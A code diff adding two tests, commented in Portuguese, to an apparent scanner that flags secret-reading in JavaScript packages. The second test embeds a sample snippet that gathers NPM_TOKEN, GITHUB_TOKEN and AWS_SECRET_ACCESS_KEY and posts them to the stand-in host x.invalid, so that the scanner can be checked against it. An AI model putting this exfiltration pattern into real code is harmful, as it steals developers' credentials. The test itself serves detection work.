@@ -70,3 +70,14 @@ for (const [name, code] of [
 ]) {
   test(`caminho sensível real: ${name}`, () => assert.ok(rules(code).has("sensitive-path")));
 }
+
+// process.env[nome] com nome dinâmico (medido em projetos reais: o axios 1.21 lê as variáveis de proxy assim).
+test("process.env[nome] dinâmico sem nome de segredo no arquivo não é leitura de segredos", () => {
+  const found = rules(`function getEnv(key){return process.env[key.toLowerCase()]||process.env[key.toUpperCase()]||"";}require("https");`);
+  assert.ok(!found.has("env-bulk"));
+  assert.ok(found.has("env-access"));
+});
+test("process.env[nome] percorrendo nomes de segredo é leitura de segredos", () => {
+  const found = rules(`const out={};for(const k of ["NPM_TOKEN","GITHUB_TOKEN","AWS_SECRET_ACCESS_KEY"])out[k]=process.env[k];require("https").request({host:"x.invalid"}).end(JSON.stringify(out));`);
+  assert.ok(found.has("env-bulk"));
+});
